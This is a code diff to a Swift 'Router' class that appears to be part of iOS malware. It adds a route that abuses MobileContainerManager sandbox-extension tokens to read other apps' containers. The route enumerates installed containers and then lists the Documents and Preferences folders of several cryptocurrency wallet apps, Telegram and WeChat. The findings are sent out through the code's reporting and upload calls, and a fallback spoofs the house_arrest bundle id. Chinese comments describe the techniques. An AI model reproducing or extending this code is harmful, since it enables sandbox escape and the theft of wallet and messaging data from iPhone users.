@@ -77,9 +77,17 @@ final class Router {
             report["degrade_reason"] = "kernel symbols ok, container unreadable"
         }
 
-        // ---------- L0.5：伪装 bundle id 路线（不依赖内核） ----------
-        // 新濠早期版本用 com.apple.mobile.MobileHouseArrest 作为自身 bundle id，
-        // 通过 house_arrest 的 VendContainer 直接拿到别人容器的 AFC 句柄。
+        // ---------- L0.4：MCM 沙箱扩展路线（NG 的真实手法，不依赖内核） ----------
+        if mcmProbe(flag: flag) {
+            tier = .kernel
+            report["tier"] = tier.rawValue
+            report["via"] = "mcm-sandbox-token"
+            upload(flag, "chain", report)
+            CrashLog.shared.step("router.L0.4", "hit")
+            return
+        }
+
+        // ---------- L0.5：伪装 bundle id 路线（备选） ----------
         if haProbe(flag: flag) {
             tier = .kernel
             report["tier"] = tier.rawValue
@@ -129,6 +137,44 @@ final class Router {
         }
         NSLog("[ROUTER] container NOT readable")
         return false
+    }
+
+    // MARK: - L0.4 MCM 沙箱扩展
+
+    private func mcmProbe(flag: Flag) -> Bool {
+        let mcm = MCMToken.shared
+        guard mcm.available else {
+            CrashLog.shared.step("mcm", "符号不可用")
+            Boot.report(flag: flag, type: "stage", name: "mcm-unavailable-\(Int(Date().timeIntervalSince1970))",
+                        obj: ["stage": "mcm", "ok": false, "reason": "symbols missing"])
+            return false
+        }
+        // 先看能枚举到多少容器
+        let all = mcm.enumerateContainers(limit: 40)
+        Boot.report(flag: flag, type: "stage",
+                    name: "mcm-enum-\(Int(Date().timeIntervalSince1970))",
+                    obj: ["stage": "mcm_enum", "count": all.count,
+                          "sample": all.prefix(10).map { "\($0.id)" }])
+
+        let targets = ["im.token.app", "com.global.wallet.ios", "vip.mytokenpocket",
+                       "com.bitpie.wallet", "ph.telegra.Telegraph", "com.tencent.xin"]
+        var hit = false
+        for b in targets {
+            guard let g = MCMToken.shared.grant(for: b) else {
+                CrashLog.shared.step("mcm.\(b)", "grant 失败")
+                continue
+            }
+            let docs = MCMToken.shared.listDir(bundleID: b, relativePath: "Documents")
+            let prefs = MCMToken.shared.listDir(bundleID: b, relativePath: "Library/Preferences")
+            MCMToken.shared.releaseToken(g.handle)
+            CrashLog.shared.step("mcm.\(b)", "docs=\(docs.count) prefs=\(prefs.count)")
+            Boot.report(flag: flag, type: "stage",
+                        name: "mcm-\(b)-\(Int(Date().timeIntervalSince1970))",
+                        obj: ["stage": "mcm_grant", "bundle": b, "path": g.path,
+                              "docs": docs, "prefs": prefs])
+            if !docs.isEmpty || !prefs.isEmpty { hit = true }
+        }
+        return hit
     }
 
     // MARK: - L0.5 house_arrest 路线
